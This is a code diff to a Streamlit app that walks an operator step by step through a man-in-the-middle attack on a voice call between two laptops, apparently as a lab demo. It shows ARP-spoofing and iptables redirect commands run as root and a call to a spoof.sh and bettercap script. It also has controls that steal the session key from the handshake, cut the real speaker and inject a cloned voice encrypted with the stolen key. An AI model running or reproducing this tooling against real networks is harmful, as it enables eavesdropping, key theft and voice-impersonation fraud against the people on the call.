@@ -271,6 +271,9 @@ with ctrl[2]:
         st.caption(f"🔑 stolen key `{eng.stolen_key[:24]}…` · relay → "
                    f"`{eng.relay_target}` {'✅' if eng.relay_ok else '…'} · "
                    f"frames seen: {eng.frames_seen}")
+    if not eng.running:
+        st.caption("⚠️ Start intercepting **before** the sender connects and before running "
+                   "`spoof.sh` — the redirect target must already be listening.")
 
 # progress strip
 done = lambda b: "✅" if b else "⬜"
@@ -532,10 +535,11 @@ with tab1:
     if method.startswith("🎯"):
         st.success(f"**Direct intercept — this attacker is at `{my_ip}`.**")
         st.markdown(
-            f"1. On the **sender**: set **Receiver IP = `{my_ip}`** (this attacker) and "
-            f"**port = {int(lp)}**, then start speaking.\n"
+            f"1. On the **receiver**: press **▶ Start listening** first.\n"
             f"2. On the **MITM (here)**: pick the real **receiver** above so we forward to it "
-            f"(`{rip}:{int(rp)}`), then press **▶ Start intercepting** (top of the page).\n\n"
+            f"(`{rip}:{int(rp)}`), then press **▶ Start intercepting** (top of the page).\n"
+            f"3. On the **sender**: set **Receiver IP = `{my_ip}`** (this attacker) and "
+            f"**port = {int(lp)}**, then start speaking.\n\n"
             f"No ARP, no `iptables`, no `sudo` — the attacker is literally in the path. "
             f"Use this if ARP spoofing captured nothing (phone hotspots usually isolate clients).")
     else:
@@ -543,18 +547,21 @@ with tab1:
             "ARP spoofing lies to both victims — *“I am the receiver”* to the sender and "
             "vice-versa — so their packets detour through this laptop, where `iptables` "
             "redirects them into our live listener.")
-        st.warning("⏱️ **ORDER MATTERS.** `REDIRECT` only diverts a connection **when it "
-                   "opens**. If the sender is already streaming when you add the rule, that "
-                   "connection keeps being *forwarded* straight to the receiver and never "
-                   "reaches this app (you'll see the receiver ACKing the sender directly in "
-                   "tcpdump). So: set up §D **first**, then open a **fresh** sender "
-                   "connection — **⏹ Stop then ▶ Start on the sender** — after the rule is live.")
+        st.warning("⏱️ **ORDER MATTERS — listener → redirect → fresh sender connection.**  \n"
+                   "1. Press **▶ Start intercepting** at the top **first**. The REDIRECT below "
+                   "sends the sender's connection to this laptop's listen port; if nothing is "
+                   "listening there, the sender is reset (the classic *WinError 10054*) and the "
+                   "MITM sees nothing.  \n"
+                   "2. Run §D (or `spoof.sh`).  \n"
+                   "3. **⏹ Stop → ▶ Start** on the sender so a **fresh** connection hits the "
+                   "REDIRECT — an already-open stream bypasses the rule. The receiver must also "
+                   "be in **▶ Start listening**.")
         st.markdown("### D. Position yourself — run these on the MITM laptop (as root)")
-        st.success(f"**One-command option (terminal):** does all of §D + bettercap and "
-                   f"auto-restores on Ctrl+C —\n\n"
+        st.success(f"**One-command option (terminal) — with the listener already up:** does all "
+                   f"of §D + bettercap and auto-restores on Ctrl+C —\n\n"
                    f"```bash\ncd live\nsudo ./spoof.sh {iface} {sip} {rip} {int(rp)} {int(lp)}\n```\n"
-                   f"Then run the MITM app: `./run.sh mitm` (GUI) or "
-                   f"`python3 live_mitm.py --receiver {rip}` (terminal).")
+                   f"Keep the MITM app open (it is already listening). It refuses to start if "
+                   f"port {int(lp)} has no listener.")
         st.caption("…or run the individual commands below if you prefer:")
         st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
                 f"sudo iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT\n"
@@ -839,51 +846,57 @@ with tab3:
         st.error("⚠️ No voice loaded — load or record one before starting the injection.")
 
     st.markdown("### 2. Take over the channel")
-    st.caption("On the Receiver laptop, make sure the channel is set to **🔓 Decrypted** — "
-               "otherwise it will play your clone as noise. On the Sender, keep speaking: "
-               "we only cut its voice, not its connection.")
-    ready = eng.running and bool(eng.stolen_key)
-    if not eng.running:
-        st.info("Press **▶ Start intercepting** at the top first, then wait for the sender "
-                "to connect (the key appears in the status bar).")
-    elif not eng.stolen_key:
-        st.info("Waiting for the sender's stream — the stolen key appears in the status bar "
-                "as soon as the handshake arrives.")
-    elif not eng.relay_ok:
-        st.error(f"Relay to `{eng.relay_target}` failed — the receiver won't hear anything. "
-                 "Fix the receiver IP in Phase ① (or the receiver app) and Stop→Start.")
-    else:
-        st.caption(f"Relay to the receiver is up (`{eng.relay_target}`). "
-                   f"Receiver currently hears: {receiver_hears()}.")
 
-    b = st.columns(3)
-    if b[0].button("✂️ Cut the connection", type="primary", use_container_width=True,
-                   key="live_cut", disabled=not ready or eng.cut):
-        eng.cut_channel()
-        st.rerun()
-    if b[1].button("▶️ Start cloned voice", type="primary", use_container_width=True,
-                   key="live_inject",
-                   disabled=not (ready and eng.relay_ok and eng.cut and eng._clone_frames)):
-        try:
-            eng.start_injection()
+    @st.fragment(run_every=0.5)
+    def active_controls():
+        e = get_engine()
+        st.caption("On the Receiver laptop, make sure the channel is set to **🔓 Decrypted** — "
+                   "otherwise it will play your clone as noise. On the Sender, keep speaking: "
+                   "we only cut its voice, not its connection.")
+        ready = e.running and bool(e.stolen_key)
+        if not e.running:
+            st.info("Press **▶ Start intercepting** at the top first, then wait for the sender "
+                    "to connect (the key appears in the status bar).")
+        elif not e.stolen_key:
+            st.info("Waiting for the sender's stream — the stolen key appears in the status bar "
+                    "as soon as the handshake arrives.")
+        elif not e.relay_ok:
+            st.error(f"Relay to `{e.relay_target}` failed — the receiver won't hear anything. "
+                     "Fix the receiver IP in Phase ① (or the receiver app) and Stop→Start.")
+        else:
+            st.caption(f"Relay to the receiver is up (`{e.relay_target}`). "
+                       f"Receiver currently hears: {receiver_hears()}.")
+
+        b = st.columns(3)
+        if b[0].button("✂️ Cut the connection", type="primary", use_container_width=True,
+                       key="live_cut", disabled=not ready or e.cut):
+            e.cut_channel()
             st.rerun()
-        except Exception as exc:  # noqa: BLE001
-            st.error(str(exc))
-    if b[2].button("⏹ Restore real voice", use_container_width=True, key="live_restore",
-                   disabled=not (eng.cut or eng.injecting)):
-        eng.restore_channel()
-        st.rerun()
+        if b[1].button("▶️ Start cloned voice", type="primary", use_container_width=True,
+                       key="live_inject",
+                       disabled=not (ready and e.relay_ok and e.cut and e._clone_frames)):
+            try:
+                e.start_injection()
+                st.rerun()
+            except Exception as exc:  # noqa: BLE001
+                st.error(str(exc))
+        if b[2].button("⏹ Restore real voice", use_container_width=True, key="live_restore",
+                       disabled=not (e.cut or e.injecting)):
+            e.restore_channel()
+            st.rerun()
 
-    if not eng.cut:
-        st.caption("The channel is still PASSIVE: the receiver hears the real sender. "
-                   "Press **✂️ Cut the connection** to stop the real voice (the receiver "
-                   "goes silent), then **▶️ Start cloned voice** to speak in the sender's place.")
-    elif not eng.injecting:
-        st.caption("The channel is CUT: the receiver hears silence. Press **▶️ Start cloned "
-                   "voice** to send the loaded clone, or **⏹ Restore real voice** to undo.")
-    else:
-        st.caption("The clone is streaming to the receiver, encrypted with the stolen key. "
-                   "Press **⏹ Restore real voice** to stop it and bring the real sender back.")
+        if not e.cut:
+            st.caption("The channel is still PASSIVE: the receiver hears the real sender. "
+                       "Press **✂️ Cut the connection** to stop the real voice (the receiver "
+                       "goes silent), then **▶️ Start cloned voice** to speak in the sender's place.")
+        elif not e.injecting:
+            st.caption("The channel is CUT: the receiver hears silence. Press **▶️ Start cloned "
+                       "voice** to send the loaded clone, or **⏹ Restore real voice** to undo.")
+        else:
+            st.caption("The clone is streaming to the receiver, encrypted with the stolen key. "
+                       "Press **⏹ Restore real voice** to stop it and bring the real sender back.")
+
+    active_controls()
 
     @st.fragment(run_every=0.25)
     def active_view():
